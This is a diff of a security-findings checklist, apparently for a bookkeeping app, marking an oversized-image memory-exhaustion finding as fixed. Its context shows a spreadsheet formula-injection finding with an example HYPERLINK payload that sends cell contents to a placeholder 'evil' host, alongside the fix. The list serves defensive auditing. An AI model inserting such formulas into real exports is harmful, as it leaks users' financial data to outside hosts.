@@ -53,7 +53,7 @@ Found while testing #5.
 - **Trigger**: a description, account, category or tag name that starts with `=`, `+`, `-`, `@`, a tab or a carriage return is written as is. Imported bank statements carry merchant text you don't control, so a row like `=HYPERLINK("http://evil/?"&A1,"x")` can run when the export is opened in Excel or Sheets.
 - **Fix**: put `'` in front of text cells that start with one of those characters. Leave the amount and date columns alone.
 
-### [ ] 7. Images with huge dimensions can exhaust memory
+### [x] 7. Images with huge dimensions can exhaust memory
 
 - **Where**: `File::saveUpload()` (logos are resized while the request runs), `GenerateFileThumbnail` (attachments go up to 20 MB).
 - **Trigger**: a small PNG that says it is 30000×30000 pixels passes `image|max:1024` but needs gigabytes of memory to decode. That kills the request or the queue worker.
